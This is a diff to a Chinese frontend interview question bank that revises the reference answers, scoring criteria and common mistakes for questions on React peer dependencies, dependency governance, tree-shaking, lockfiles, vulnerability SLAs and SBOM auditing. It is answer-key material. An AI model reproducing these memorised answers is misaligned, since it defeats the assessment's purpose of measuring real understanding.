+- 所有插件同样只声明 peerDependencies；宿主项目安装唯一一份 React，组件库与全部插件共享同一实例——Context、Hooks 都建立在"同一份 React 模块对象"上，多实例直接报 `Invalid hook call` 或 Context 失效。
+- Monorepo 场景用 pnpm catalogs 统一 React 版本声明，避免各子包写出不同范围。
+- 验收手段：CI 跑 `npm ls react` / `pnpm why react`，出现多版本即失败；用 `@manypkg/cli` 检查各包 peer 范围一致性。
 
-### 多版本共存与隔离
+### 3. 业务方必须用不同 React 版本时的隔离方案
 
-当业务方确实需要混用不同 React 版本时，可采用：
+1. 微前端隔离（推荐）：不同 major 的 React 放在不同子应用，通过 qiankun/Module Federation/iframe 隔离运行时，各自带各自 React；跨子应用通信走自定义事件而非共享 Context。
+2. 多产物分发：组件库发布 `dist/react17` 与 `dist/react18` 条件入口，宿主按自身版本选用；适合 API 差异可适配的场景。
+3. webpack/vite alias：仅适用于"独立渲染树"（如嵌入的独立小部件），把该子树的 react 指向另一版本。同一渲染树内混用两个 React 必然崩，alias 不能这么用。
 
-1. **微前端隔离**：
-   - 不同子应用使用不同 React 版本，通过 Module Federation / qiankun / iframe 隔离运行时。
-   - 每个子应用独立安装 React，避免全局冲突。
+### 4. 流程保障
 
-2. **alias 方案**：
-   - 在 webpack/vite 中为某个子系统配置 alias，使其引用特定版本的 React。
-   - 但同一运行时下仍可能触发 Hook 规则问题，仅适用于独立渲染树。
+- 组件库 CI 建 peer 版本矩阵（React 16/17/18 各跑一遍测试），防止"只在最新版测过"。
+- 支持矩阵写进文档与 README；React 升 major 时组件库先发 beta，业务方灰度验证后再转正。
 
-3. **独立构建产物**：
-   - 组件库发布时提供多个版本的产物（如 `dist/react18`、`dist/react19`）。
-   - 业务方根据项目 React 版本选择对应入口。
-
-### 工具与流程保障
-
-- 使用 `@manypkg/cli` 检查 peerDependencies 版本是否一致。
-- CI 中运行 `npm ls react` 或 `pnpm why react` 确保没有重复版本。
-- 在文档中明确组件库支持的 React 版本矩阵。
-
-### 最佳实践
-
-- 组件库永远不要自行安装 React。
-- 对可选 peer 明确标记 optional。
-- 升级 React 大版本时，组件库先发布 beta，业务方灰度验证。
 
 **评分维度**：
 - 能正确说明组件库 peerDependencies 声明方式（25%）
@@ -4396,10 +4527,12 @@ SRI（Subresource Integrity）通过为外部资源指定内容哈希，让浏�
 - 能提出工具和流程保障（20%）
 
 **常见错误**：
-- 把 React 放进组件库的 dependencies，导致多版本共存。
-- 不声明 peerDependencies，依赖业务方“自觉”安装。
-- 用 alias 强行让同一运行时使用两个 React 版本，导致 Hook 错误。
-- 升级 React 大版本时没有 beta 和灰度机制。
+
+- 把 react 写进组件库的 dependencies：宿主项目出现两个 React 实例，Hooks 报 `Invalid hook call`，Context 跨库传不下去。
+- peer 范围写精确版本（`"react": "18.2.0"`），宿主任何 minor 升级都触发安装冲突警告。
+- 用 webpack alias 让同一页面同一渲染树里两个模块各用一个 React 版本——单例约束被破坏，运行时随机崩。
+- 组件库发版不做 peer 矩阵测试，新版 React 的 StrictMode/并发特性差异到业务方才暴露。
+
 
 **延伸追问**：
 - npm 7+ 默认安装 peerDependencies，这对组件库发布有什么影响？
@@ -4431,67 +4564,44 @@ SRI（Subresource Integrity）通过为外部资源指定内容哈希，让浏�
 
 **参考答案**：
 
-### 治理体系框架
+多团队治理的关键不是"管得严"，而是"默认路径就是正确路径"：规范写成工具与门禁，让守规矩的成本低于绕开的成本。
 
-~~~
-规范层：依赖管理规范 + 目录/分类标准
-    ↓
-工具层：共享配置 + 扫描工具 + CI 门禁
-    ↓
-流程层：新增/升级审批 + 漏洞响应 + 定期复盘
-    ↓
-组织层：治理委员会 + 负责人 + 度量指标
-~~~
+### 四层体系
+
+```text
+规范层：依赖管理规范（分类、禁入清单、升级流程）
+  ↓
+工具层：共享配置包 + 扫描工具 + CI 门禁
+  ↓
+流程层：新增审批 + 漏洞 SLA + lockfile 纪律
+  ↓
+组织层：治理小组 + 核心依赖 owner + 度量复盘
+```
 
 ### 规范层
 
-- 制定《前端依赖管理规范》，明确：
-  - 允许使用的包管理器及版本（如 pnpm 8.x）。
-  - 依赖分类标准（dependencies / devDependencies / peerDependencies）。
-  - 禁止引入的包类型（如带远程 postinstall 的未审计包）。
-  - lockfile 提交、更新、冲突解决流程。
+- 统一包管理器与版本（如 pnpm 9.x，`packageManager` 字段 + Corepack 强制）。
+- 明确依赖分类纪律（dependencies/devDependencies/peerDependencies 各放什么）、禁引清单（未审计的带 postinstall 包、明确不再维护的包）。
+- lockfile 纪律：必须提交、禁止手改、CI 严格模式安装。
 
 ### 工具层
 
-- **共享配置包**：
-  - `@company/tsconfig`、`@company/eslint-config`、`@company/prettier-config`。
-  - 统一 `.npmrc` 模板，指向企业内部 registry。
-
-- **扫描与门禁**：
-  - `depcheck` / `knip` 检测幽灵依赖和未使用依赖。
-  - `pnpm audit` / `snyk` 检测 CVE。
-  - `license-checker` / `pnpm licenses list` 检测许可证合规。
-  - `socket.dev` 检测恶意行为和 typosquatting。
-
-- **自动化升级**：
-  - Renovate/Dependabot 统一提依赖升级 PR。
-  - 对核心依赖（React、Vue、TypeScript）设置 group update，避免碎片化。
+- 共享配置即代码：`@company/eslint-config`、`@company/tsconfig`、统一 `.npmrc` 模板，版本化分发。
+- 自动化检查进 CI：depcheck/knip（幽灵与冗余依赖）、audit/Snyk（CVE）、license-checker/`pnpm licenses list`（许可证）、Socket（行为风险与 typosquatting）。
+- 自动升级：Renovate 统一提 PR，核心依赖（React/Vue/TypeScript）按 group 合并升级，避免各团队版本碎片化。
 
 ### 流程层
 
-- **新增依赖审批**：
-  - 在内部系统提交申请，说明用途、许可证、维护状态、替代方案。
-  - 安全/架构团队定期 review 高风险包。
-
-- **漏洞响应 SLA**：
-  - critical：7 天修复；high：30 天；moderate：90 天。
-  - 建立漏洞看板，每周例会同步进展。
-
-- **lockfile 冲突处理**：
-  - 禁止手动编辑 lockfile。
-  - 冲突时由包管理器重新生成，并跑完全量测试。
+- 新增依赖：轻量审批单（用途、替代品对比、许可证、维护状态），高危特征自动升级给安全团队；审批要限时速率（如 2 个工作日内默认通过），否则业务一定绕开。
+- 漏洞 SLA 分级：critical 24h-7d、high 30d、moderate 90d，配合漏洞看板每周过。
+- lockfile 冲突：一律用包管理器重新生成 + 全量测试，禁止手工编辑。
 
 ### 组织层
 
-- 成立“前端依赖治理小组”，由各团队代表组成。
-- 指定每个核心依赖的 owner，负责升级决策。
-- 度量指标：依赖总数、重复版本数、漏洞数量、许可证违规数、lockfile 冲突次数。
+- 治理小组由各团队代表组成，避免"平台组拍脑袋、业务团队抵触"。
+- 每个核心依赖指定 owner，对升级窗口和 breaking change 沟通负责。
+- 度量少量关键指标：依赖总数、重复版本数、超期未修漏洞数、lockfile 冲突次数，季度复盘并清理僵尸依赖；常用功能沉淀内部公共库，消灭重复造轮子。
 
-### 最佳实践
-
-- 从“重规范轻执行”转向“工具驱动、门禁保证”。
-- 每季度做一次依赖健康度复盘，清理僵尸依赖。
-- 对常用功能建立内部公共库，避免各团队重复引入不同实现。
 
 **评分维度**：
 - 能构建规范、工具、流程、组织四层治理体系（35%）
@@ -4500,10 +4610,12 @@ SRI（Subresource Integrity）通过为外部资源指定内容哈希，让浏�
 - 能提出可量化的治理指标（10%）
 
 **常见错误**：
-- 只发规范文档，没有工具和门禁落地。
-- 各团队各自为政，没有统一的 registry 和扫描策略。
-- 只在出安全事件后才治理，没有常态化机制。
-- 度量指标过于复杂，团队无法持续跟踪。
+
+- 治理等于发规范文档：没有 lint 规则和 CI 门禁，三个月后无人遵守，规范反而损害治理权威。
+- 一刀切"禁止新增任何依赖"或审批周期按周计，业务方为赶进度直接 copy 源码进仓库，形成更糟的不可治理形态。
+- 核心依赖没有 owner：React 大版本升级永远"等等再说"，技术债滚到非迁不可时成本翻倍。
+- 指标设计贪多求全：几十个看板没人看，最后退化成只看漏洞数量一个数。
+
 
 **延伸追问**：
 - 如何说服业务团队接受“新增依赖必须审批”的流程？
@@ -4566,34 +4678,26 @@ export const Modal = () => <dialog>Open</dialog>;
 
 **参考答案**：
 
-### 输出结果
+### 逐问分析
 
-1. **`Modal` 导出**：如果只导入 `Button` 且 webpack 启用生产模式 + usedExports，则 `Modal` 的导出通常会被移除。
-2. **`console.log`**：
-   - `"Button side effect"` 大概率保留，因为 `Button.js` 中导入了 CSS 文件，而 `sideEffects` 声明 `*.css` 有副作用，整个模块被视为有副作用，无法完全移除。
-   - `"Modal side effect"` 大概率被移除，因为 `Modal.js` 没有任何 side effect 声明，且 `Modal` 导出未被使用。
-3. **`button.css`**：
-   - `sideEffects: ["*.css", "*.less"]` 时会被打包。
-   - `sideEffects: false` 时，CSS 导入可能被视为无副作用并被移除，导致样式丢失。
+1. Modal 是否被移除：会。生产模式下 webpack 开启 `usedExports`，`Modal` 导出未被任何模块引用；同时 `sideEffects` 数组只声明了 `*.css`/`*.less`，`Modal.js` 不在其中，整个模块被判定为"无副作用 + 导出未使用"，webpack 连模块带顶层语句一起跳过，`Modal` 不会出现在产物中。
+2. 两条 console.log 的去留：
+   - `Button side effect` 保留。`Button.js` 顶层有 `import "./button.css"`，而 `button.css` 命中 `sideEffects: ["*.css"]`，该导入被标记为有副作用，整个 `Button.js` 模块不可删除，其顶层 `console.log` 随之保留。
+   - `Modal side effect` 移除。`Modal` 未被使用且模块无副作用，webpack 连顶层表达式一起摇掉——"写了 console.log"救不了它。
+3. `sideEffects: false` 时 button.css 的去留：会被摇掉。`false` 声明包内所有文件无副作用，`import "./button.css"` 这类纯副作用导入被视为可安全删除，按钮功能正常但样式丢失——这是组件库发布事故的高发点。
 
-### 原因分析
+### 原理归纳
 
-- webpack 的 tree-shaking 基于 ES modules 静态分析和 `sideEffects` 字段。
-- `sideEffects: false` 表示整个包所有模块都无副作用，webpack 可以安全移除未使用的导出和顶层表达式。
-- `sideEffects: ["*.css", "*.less"]` 表示匹配这些文件的模块有副作用，导入这些文件的模块会被认为有副作用，不能被完全删除。
-- `console.log` 属于顶层副作用表达式，如果模块整体被标记为有副作用，则保留；否则如果导出未被使用且模块无副作用，则移除。
-
-### 正确写法
-
-- 组件库的 `sideEffects` 应该精确列出真正有副作用的文件类型，如 CSS、polyfill、全局变量注册文件。
-- 避免在源码顶层写无意义的 `console.log`，它们会干扰 tree-shaking。
-- 对 CSS 导入，使用 `*.css` 的 sideEffects 声明，确保样式不会被误删。
+- tree-shaking 依赖两个条件：ESM 静态结构（`module` 字段指向 ESM 产物）+ 正确的 `sideEffects` 标注；CJS 产物（只有 `main`）webpack 基本摇不动。
+- `sideEffects` 的作用域是"文件级"：命中的文件保留副作用，未命中的文件在导出未使用时可整体删除。
+- barrel file（index 全量 re-export）本身不是问题，前提是 sideEffects 标注准确；标注错误时 barrel file 会放大损失：要么整库被打进来，要么误删有副作用的模块。
 
 ### 最佳实践
 
-- 发布库时提供 `sideEffects`、`module`、`exports` 字段，帮助 bundler 优化。
-- 用 `webpack-bundle-analyzer` 验证 tree-shaking 效果。
-- 对 polyfill 或全局注册文件，显式声明为有副作用。
+- 库同时发布 ESM（`module`/`exports`）与 CJS，sideEffects 精确列出 CSS、polyfill、自注册模块。
+- 源码顶层不写 `console.log` 等调试语句——它们在有副作用的模块里会原样进业务方产物。
+- 用 `webpack-bundle-analyzer` 在业务侧做"只 import Button"的冒烟验证，确认 Modal 与未使用模块确实被摇掉。
+
 
 **评分维度**：
 - 能正确判断 Modal 是否被移除（25%）
@@ -4602,10 +4706,12 @@ export const Modal = () => <dialog>Open</dialog>;
 - 能给出库发布的最佳实践（15%）
 
 **常见错误**：
-- 认为 `sideEffects: false` 只会移除未使用导出，不知道也会移除 CSS 导入。
-- 把有副作用的 polyfill 模块也放在无副作用包中，导致功能缺失。
-- 在源码顶层写大量 console.log，污染业务产物。
-- 不提供 `module` 字段，导致 webpack 无法对 CJS 产物做 tree-shaking。
+
+- 以为 `sideEffects: false` 只影响未使用的导出：它同样会让 `import "./button.css"` 这类纯副作用导入被删除，功能正常、样式全丢。
+- 以为模块里写了顶层 `console.log` 就一定能保留：模块导出未使用且无副作用标注时，顶层语句会被一起摇掉。
+- 库只发 CJS 产物（无 `module` 字段）却指望 tree-shaking 生效：webpack 对 CJS 的静态分析能力极弱，基本全量打包。
+- 把含全局副作用的文件（polyfill、样式、自注册逻辑）漏出 sideEffects 数组，被误删后线上功能静默缺失，且本地开发（dev 模式不摇树）完全发现不了。
+
 
 **延伸追问**：
 - `package.json` 的 `exports` 字段如何影响 tree-shaking 和产物选择？
@@ -4640,11 +4746,9 @@ export const Modal = () => <dialog>Open</dialog>;
 
 **参考答案**：
 
-### 依赖声明策略
+### 1. peer / dev / dependencies 的搭配
 
-组件库 `package.json` 示例：
-
-~~~json
+```json
 {
   "peerDependencies": {
     "react": ">=16.8.0 <19.0.0",
@@ -4658,42 +4762,29 @@ export const Modal = () => <dialog>Open</dialog>;
     "react-dom": "^18.2.0"
   }
 }
-~~~
+```
 
-- **peerDependencies**：声明宿主必须提供 React，组件库与宿主共用同一版本。
-- **devDependencies**：本地开发/测试使用，发布时不传递。
-- **dependencies**：组件库不声明 React，避免多版本共存。
+- `peerDependencies`：声明"宿主必须提供 React，组件库与宿主共享同一实例"。React 进 `dependencies` 是组件库最经典的事故来源——宿主会同时存在两份 React，Hooks 直接报 `Invalid hook call`。
+- `devDependencies`：本地跑 Storybook/单测必须有一份真实 React，但它只存在于开发期，不随发布传递。
+- 注意 npm 7+ 会在宿主安装时自动安装 peerDependencies 并做版本检查，范围写太窄（如精确版本）会让宿主升级受阻。
 
-### 是否提交 package-lock.json
+### 2. 组件库要不要提交 package-lock.json
 
-对于 **库项目**，通常 **不建议提交 package-lock.json**（但需提交 lockfile 的应用项目强烈建议提交）。原因：
+npm 安装一个库时**完全忽略库自带的 lockfile**——消费者只用自己的 lockfile。因此存在两种合理流派：
 
-- 库的消费方使用自己的 lockfile，组件库的 lockfile 不会被安装。
-- 提交 lockfile 可能让 CI 测试环境过于固定，无法覆盖 peer 版本范围内的多种组合。
-- 推荐在 CI 中通过矩阵测试覆盖多个 React 版本（如 16、17、18、19）。
+- 不提交派：库的 lockfile 对消费者无效；且 CI 应覆盖 peer 范围内多个 React 版本，锁定单一版本反而让测试环境失真。
+- 提交派（当前更常见）：保证库自身 CI 的可复现性，贡献者环境一致；同时用矩阵测试覆盖 peer 范围。lockfile 锁的是"开发环境"，不是"支持范围"。
 
-例外：如果组件库包含可独立运行的示例应用或文档站点，这些应用目录可以提交各自的 lockfile。
+关键是理解：提不提交影响的都是库自己的开发/CI，绝不影响消费者。例外是库仓库里的示例应用/文档站，它们是"应用"，应各自提交 lockfile。
 
-### CI 与本地安装策略
+### 3. CI 与本地安装策略
 
-- **本地开发**：
-  - `pnpm install` 安装 devDependencies 中的 React 用于测试。
-  - 使用 storybook / vitest / testing-library 做组件测试。
+- 本地：`pnpm install` 正常解析，devDependencies 提供测试用 React。
+- CI 分两层：
+  - 基准层：`--frozen-lockfile`（若提交 lockfile）保证日常检查可复现。
+  - 矩阵层：对 peer 范围内的每个 React major（16/17/18）临时改写版本安装并跑全量测试，不用 frozen 模式——这一层防的是"只在最新版上绿"。
+- 发布前：`npm pack` 检查最终 package.json（React 只在 peerDependencies 中）、检查产物没有误打包 React 源码，再做一次"装到空项目"的冒烟。
 
-- **CI 测试**：
-  - 运行 peer 版本矩阵：`react@16`、`react@17`、`react@18`、`react@19` 分别跑测试。
-  - 对每一种组合临时覆盖 devDependencies 中的 React 版本。
-  - 用 `--no-frozen-lockfile`（库项目无 lockfile），确保解析到目标版本。
-
-- **发布前检查**：
-  - `npm pack` 检查最终 package.json 是否只包含 peerDependencies 中的 React，没有 dependencies。
-  - 验证产物中是否误打包了 React 代码。
-
-### 最佳实践
-
-- 文档中明确支持的 React 版本矩阵。
-- 使用 `exports` 字段提供多个入口，避免内部路径被业务方直接引用。
-- 对 breaking change 的 peer 版本升级，组件库同步发 major 版本。
 
 **评分维度**：
 - 能正确搭配 peer/dev/dependencies（35%）
@@ -4702,10 +4793,12 @@ export const Modal = () => <dialog>Open</dialog>;
 - 能给出发布前检查清单（15%）
 
 **常见错误**：
-- 把 React 放进组件库 dependencies，导致业务方多版本冲突。
-- 组件库提交 package-lock.json 且 CI 严格冻结，无法覆盖多个 React 版本。
-- devDependencies 中不安装 React，本地测试跑不起来。
-- 发布产物中误打包了 React 代码。
+
+- 把 React 同时写进 dependencies 和 peerDependencies：语义冲突，dependencies 优先生效，宿主照样拿到两份 React。
+- 以为"库提交了 lockfile，消费者环境就能复现"：npm 装库时完全无视库自带的 lockfile，它只是开发环境快照。
+- CI 只用 frozen lockfile 测一个 React 版本，peer 范围内老版本的回归缺陷到业务方升级时才爆。
+- devDependencies 里不放 React，新同事 clone 下来跑 Storybook 直接报模块缺失，排查半天才发现要自己装。
+
 
 **延伸追问**：
 - npm 7+ 默认安装 peerDependencies，对组件库测试有什么影响？
@@ -4740,58 +4833,41 @@ export const Modal = () => <dialog>Open</dialog>;
 
 **参考答案**：
 
-### SLA 制定
+SLA 的本质是风险分级调度：让真正危险的漏洞被最快处理，同时承认工程现实——不是所有 CVE 都值得立刻升 major。
 
-参考业界实践：
+### 1. 按等级制定 SLA
 
-| 等级 | 修复时效 | 处理要求 |
+| 等级 | 修复时效 | 动作要求 |
 |------|---------|---------|
-| critical | 7 天内 | 立即评估影响，必要时下线功能或临时屏蔽 |
-| high | 30 天内 | 优先升级，安排专项 PR |
-| moderate | 90 天内 | 纳入常规迭代，结合业务节奏修复 |
-| low | 180 天内或接受风险 | 记录在风险登记册，定期复核 |
+| critical（有公开利用/可达） | 24-72 小时 | 立即评估；可先缓解（下线功能、WAF 规则、回滚版本）再正式修复 |
+| high | 7-30 天 | 专项 PR 优先排期 |
+| moderate | 30-90 天 | 纳入常规迭代 |
+| low | 接受风险或 180 天 | 登记风险台账，季度复核 |
 
-对面向互联网的应用应更严格；内部工具可适当放宽。
+两个修正项：面向互联网的核心应用收紧一档，内部工具放宽一档；漏洞若**不可达**（项目代码根本调不到漏洞函数），可降级处理并记录依据——reachability analysis 能砍掉大半无效升级。
 
-### 修复流程
+### 2. 修复流程：升级 vs 稳定性的权衡
 
-1. **漏洞确认**：
-   - 通过 `npm audit`、`snyk`、`OSV` 确认漏洞影响版本、依赖路径。
-   - 判断项目代码是否实际调用了漏洞函数（reachable vulnerability analysis）。
+1. 确认：用 `npm audit`/Snyk/OSV 定位漏洞版本区间与引入路径（`pnpm why <pkg>`），判断是否传递依赖。
+2. 评估：修复版本的 breaking change 面；核心框架（React/Vue/webpack）升级必须走灰度。
+3. 选择修复方式（按风险从低到高）：
+   - 补丁/minor 升级：首选。
+   - 传递依赖用 `pnpm.overrides`/`npm overrides`/`yarn resolutions` 强压到安全版本，不动直接依赖。
+   - 官方未发版：`patch-package` 临时打补丁并跟踪上游 issue。
+   - 长期无修复：替换为活跃替代库，或 fork 到企业内自维护。
+4. 验证发布：全量测试 + 性能基线 + 灰度观察，修复 PR 与业务变更隔离，出问题可独立回滚。
 
-2. **影响评估**：
-   - 评估升级版本的 breaking change 风险。
-   - 对核心依赖（React、Vue、webpack）升级需走灰度。
+### 3. 无法升级依赖的风险缓释
 
-3. **修复方式选择**：
-   - 直接升级到补丁版本（patch）：风险最低，优先。
-   - 使用 `pnpm.overrides` / `npm overrides` 强制子依赖升级。
-   - 临时应用补丁（patch-package）等待官方修复。
-   - 如果无法修复，评估是否可移除该依赖或替换为替代方案。
+- 替换：用维护活跃的等价库（如 moment → dayjs）。
+- fork 自维护：仅对关键且体量可控的依赖，明确维护责任人，避免 fork 坟场。
+- 运行时隔离：高风险依赖放入沙箱 iframe/Web Worker/独立服务，限制其能触碰的 API 与网络。
+- 应用层补偿：漏洞若源于输入处理（如原型链污染、ReDoS），在边界加强输入校验与超时控制，作为正式修复前的挡板。
 
-4. **验证与发布**：
-   - 跑完全量测试、回归测试、性能基线。
-   - 灰度发布，监控错误率和关键指标。
+### 度量
 
-### 风险缓释
+漏洞 MTTR、SLA 达标率、复发率、误报豁免占比；每月复盘并清理"长期挂起"条目——挂起本身也要有过期机制。
 
-- **依赖替换**：用维护活跃的替代库替换无维护依赖。
-- **fork + 自维护**：对关键但无人维护的依赖 fork 到企业内网，自行打补丁。
-- **运行时隔离**：对高风险依赖在沙箱/iframe/Web Worker 中运行，限制其能力。
-- **网络层限制**：在 CI 和运行时限制依赖的网络 egress。
-- **WAF/输入校验**：如果漏洞涉及输入处理，在应用层增加严格校验。
-
-### 工具与度量
-
-- 使用 Dependabot/Renovate/Snyk 自动生成漏洞修复 PR。
-- 建立漏洞看板，按 SLA 跟踪每个 CVE 状态。
-- 每月复盘 MTTR（平均修复时长）、漏洞复发率、误报率。
-
-### 最佳实践
-
-- 优先选择维护活跃、社区庞大的依赖。
-- 对引入依赖做安全基线评估，避免使用长期未更新的包。
-- 建立“依赖淘汰机制”，定期清理无人维护或重复功能的包。
 
 **评分维度**：
 - 能给出按漏洞等级的 SLA（25%）
@@ -4800,10 +4876,12 @@ export const Modal = () => <dialog>Open</dialog>;
 - 能说明工具与度量指标（20%）
 
 **常见错误**：
-- 对所有 CVE 一刀切要求立即升级，忽视业务稳定性和 breaking change。
-- 不判断漏洞是否可达（reachable），浪费大量时间修复不可触发的漏洞。
-- 对无法升级的依赖没有风险缓释措施，只是简单记录。
-- 没有 SLA 和看板，漏洞修复靠口头催促。
+
+- 所有 CVE 一刀切要求 24 小时修复：团队被低危漏洞淹没，真正 critical 的反而排不上。
+- 不做可达性分析就升级：漏洞函数不在调用链上，白冒 breaking change 风险还占用发布窗口。
+- 对停更依赖只在台账里登记"已知风险"然后无限挂起：必须有替换/fork/隔离的截止动作。
+- 修复 PR 与业务需求混提，漏洞修复引发回归时无法独立回滚，被迫带着漏洞上线。
+
 
 **延伸追问**：
 - 如果官方补丁迟迟未发布，你会选择临时 fork 还是使用 patch-package？
@@ -4835,63 +4913,47 @@ export const Modal = () => <dialog>Open</dialog>;
 
 **参考答案**：
 
-### 系统目标
-
-- 每次构建自动生成符合 SPDX 或 CycloneDX 标准的 SBOM。
-- 自动识别许可证冲突、高危 CVE、未声明依赖。
-- 支持 yarn Classic 与 yarn Berry 两种 lockfile 格式。
+系统设计抓住两条主线：SBOM 的"生成-存储-检索"链路，和"许可证 + CVE"双引擎的审计与门禁。
 
 ### 整体架构
 
-~~~
+```text
 yarn.lock / .pnp.cjs
-    ↓
-SBOM 生成器（cdxgen / syft / trivy / 自研）
-    ↓
-SBOM 仓库（S3/对象存储 + 数据库索引）
-    ↓
-合规审计引擎
-  ├── 许可证检查
-  ├── CVE 扫描（OSV/NVD）
-  └── 策略门禁
-    ↓
-报告与告警（Slack/邮件/SIEM）
-~~~
+   │
+   ▼
+SBOM 生成器（cdxgen / syft / trivy，CI 内执行）
+   │
+   ▼
+SBOM 仓库（对象存储 + 版本索引数据库）
+   │
+   ▼
+审计引擎
+ ├── 许可证检查（SPDX 解析 + 企业策略）
+ ├── CVE 扫描（OSV / NVD / Grype）
+ └── 策略门禁（阻断 / 审批 / 豁免）
+   │
+   ▼
+报告与告警（CI 评论、安全看板、SIEM）
+```
 
-### SBOM 生成
+### SBOM 生成：两种 yarn 形态的差异
 
-- **yarn Classic**：直接解析 `yarn.lock`，结合 `node_modules` 生成组件清单。
-- **yarn Berry PnP**：解析 `.pnp.cjs` 中的依赖映射，无需 `node_modules`。
-- **工具选择**：
-  - `cdxgen`：支持 yarn，可输出 CycloneDX。
-  - `syft`：扫描文件系统或容器镜像，生成 SPDX/CycloneDX。
-  - `trivy`：集 SBOM 生成与漏洞扫描于一体。
+- yarn Classic：解析 `yarn.lock` 即可还原完整依赖树（含传递依赖与版本），也可结合 node_modules 补充 LICENSE 文件信息。
+- yarn Berry PnP：**没有 node_modules**，一切"遍历 node_modules 读 package.json"的工具全部失效；必须解析 `yarn.lock`（Berry 格式含 `resolution`、`checksum`）或 `.pnp.cjs` 的映射表。cdxgen/syft 对 Berry 支持较好，选型时要在 POC 里验证。
+- 输出格式：安全关联场景选 CycloneDX（生态与漏洞工具联动好），合规交付场景选 SPDX。
 
-### 合规审计
+### 合规审计引擎
 
-- **许可证**：
-  - 维护允许清单（MIT、Apache-2.0、BSD）和禁止清单（GPL-3.0、AGPL、未知许可证）。
-  - 对未知许可证触发人工审批流程。
-
-- **CVE 扫描**：
-  - 将 SBOM 上传到 OSV、Snyk、Grype 等漏洞数据库。
-  - 按漏洞等级和可达性排序，生成修复建议。
-
-- **策略门禁**：
-  - CI 中校验 SBOM 无禁止许可证、无 critical/high 未修复 CVE。
-  - 否则阻断构建。
+- 许可证：SPDX 表达式解析（处理 `(MIT OR Apache-2.0)`）；策略分允许（MIT/Apache/BSD）、禁止（GPL-3.0/AGPL/UNKNOWN）、条件（LGPL/MPL 人工评估）三档。
+- CVE：SBOM 组件批量比对 OSV/NVD，输出按等级 × 可达性排序的清单；支持豁免单（带过期时间）。
+- 门禁：CI 中阻断 = 禁止许可证命中 或 critical/high 未豁免 CVE；其余生成报告放行。
 
 ### 与发布流程集成
 
-- 每次发版 CI 中执行 `cdxgen -o bom.json`。
-- 将 SBOM 作为产物附件上传到制品库。
-- 在内部安全平台登记版本 → SBOM 映射，便于事后追溯。
+- CI 发版阶段：`cdxgen -o bom.json` → 上传 SBOM 仓库并建立"产物版本 ↔ SBOM"映射 → 跑审计门禁。
+- 历史 SBOM 定期重扫：新 CVE 披露时反查所有在役版本的影响面并主动告警——SBOM 不只是一次性交付物。
+- 内部发布包也强制生成 SBOM 并写标准许可证字段，形成端到端可审计链路。
 
-### 最佳实践
-
-- SBOM 应包含组件名、版本、供应商、许可证、哈希、来源 URL。
-- 对内部发布包也生成 SBOM，形成完整依赖链。
-- 定期重新扫描历史 SBOM，发现新 CVE 时主动告警。
 
 **评分维度**：
 - 能说明 SBOM 生成系统架构（25%）
@@ -4901,10 +4963,12 @@ SBOM 仓库（S3/对象存储 + 数据库索引）
 - 能提到 SPDX/CycloneDX 标准（10%）
 
 **常见错误**：
-- 只生成依赖列表，不标注许可证和来源，无法满足合规要求。
-- 忽视 yarn Berry PnP 没有 node_modules 的特殊性，扫描工具无法工作。
-- 只在发版时生成 SBOM，没有持续监控新漏洞。
-- 没有策略门禁，审计结果无法影响发布。
+
+- 拿遍历 node_modules 的工具去扫 yarn Berry PnP 项目：PnP 模式下根本没有 node_modules，扫出的 SBOM 是空的还以为"零依赖零风险"。
+- SBOM 只收直接依赖：真实漏洞与 copyleft 问题绝大多数藏在传递依赖里，清单必须覆盖整棵依赖树。
+- 只在发版那一刻生成 SBOM 然后归档不管：新 CVE 是每天都在披露的，历史 SBOM 不重扫就等于没有漏洞监控。
+- 门禁只看许可证不看 CVE（或只看 CVE 不看许可证）：两类风险维度不同，缺一即不合规。
+
 
 **延伸追问**：
 - 如果 SBOM 显示某个间接依赖许可证冲突，如何在不影响业务的情况下处理？
@@ -4936,62 +5000,39 @@ lockfile 不仅是安装快照，也是 CI 缓存、Docker 构建层缓存、自
 
 **参考答案**：
 
+lockfile 是三个系统的共同"事实源"：CI 用它保证可复现安装，Docker 用它切缓存层，Renovate 用它驱动升级 PR。协同的核心原则是 lockfile 只能由包管理器生成和修改，任何系统不得绕过。
+
 ### 与 CI 协同
 
-- **严格安装**：
-  - npm：`npm ci`
-  - yarn：`yarn install --frozen-lockfile`
-  - pnpm：`pnpm install --frozen-lockfile`
-- **缓存键**：以 lockfile 哈希作为缓存键，保证 lockfile 变化时缓存失效。
-
-  ~~~yaml
-  - uses: actions/cache@v4
-    with:
-      path: ~/.pnpm-store
-      key: ${{ runner.os }}-pnpm-${{ hashFiles('pnpm-lock.yaml') }}
-  ~~~
-
-- **变更检测**：
-  - PR 中如果 lockfile 行数变化超过阈值，触发额外 review。
-  - 校验 lockfile 中所有 resolved URL 来自允许域名。
+- 严格安装：`npm ci` / `pnpm install --frozen-lockfile` / `yarn install --immutable`，CI 永不更新 lockfile；lockfile 与 package.json 不一致时让构建直接失败，而不是悄悄修好。
+- 缓存：以 lockfile 哈希为缓存 key（如 GitHub Actions 的 `hashFiles('**/pnpm-lock.yaml')` 缓存 pnpm store）；lockfile 变更自动击穿旧缓存。
+- 变更哨兵：PR 中 lockfile 行数/版本数激增时要求额外 reviewer；CI 校验 `resolved` 字段全部指向企业允许的 registry 域名。
 
 ### 与 Docker 协同
 
-- **分层缓存**：
-  - 单独 COPY package.json + lockfile，先执行 install，再 COPY 源码。
-  - 这样依赖不变时，install 层命中缓存，构建更快。
+```dockerfile
+COPY package.json pnpm-lock.yaml ./
+RUN pnpm install --frozen-lockfile --prod
+COPY . .
+RUN pnpm build
+```
 
-  ~~~dockerfile
-  COPY package.json pnpm-lock.yaml ./
-  RUN pnpm install --frozen-lockfile --prod
-  COPY . .
-  RUN pnpm build
-  ~~~
-
-- **安全**：
-  - Docker 构建时也使用 `--ignore-scripts` 或 `onlyBuiltDependencies`。
-  - 多阶段构建中，构建阶段不携带 secrets。
+- 先拷 package.json + lockfile 再 install，依赖不变时该层命中构建缓存；源码改动不再击穿依赖层。
+- 反向错误：先 `COPY . .` 再 install，任何一行源码变更都会让依赖全量重装。
+- 安全：构建阶段不挂 secrets（postinstall 脚本可能读取环境）；用 BuildKit secret mount 传 registry token；生产镜像只带 `--prod` 依赖。
 
 ### 与 Renovate/Dependabot 协同
 
-- **自动升级 PR**：
-  - Renovate 读取 lockfile，生成依赖升级 PR，同时更新 lockfile。
-  - 对核心依赖（React、TypeScript）设置 group，避免一天收到几十个 PR。
+- 分组策略：核心框架（React/Vue/TypeScript 生态）按 group 合并成一个 PR，避免每天几十个升级请求互相制造 lockfile 冲突。
